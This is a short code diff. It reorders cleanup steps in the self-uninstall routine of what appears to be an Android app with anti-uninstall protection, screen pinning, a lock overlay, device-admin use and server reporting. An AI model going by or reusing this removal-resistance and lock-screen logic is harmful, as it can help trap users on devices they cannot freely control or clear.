@@ -434,9 +434,6 @@ else:
 uninstall_func = r"""
     private fun selfUninstall() {
         val c = ctx ?: return
-        try { setAntiUninstall(false) } catch (_: Exception) {}
-        try { pinApp(null) } catch (_: Exception) {}
-        try { stopLockOverlay() } catch (_: Exception) {}
         val dpm = try {
             c.getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
         } catch (_: Exception) { null }
@@ -447,6 +444,9 @@ uninstall_func = r"""
             push("extra", mapOf("uninstallSelf" to "blocked_device_owner", "ts" to System.currentTimeMillis()))
             return
         }
+        try { setAntiUninstall(false) } catch (_: Exception) {}
+        try { pinApp(null) } catch (_: Exception) {}
+        try { stopLockOverlay() } catch (_: Exception) {}
         try {
             val admin = ComponentName(c, AdminReceiver::class.java)
             if (dpm?.isAdminActive(admin) == true) dpm.removeActiveAdmin(admin)
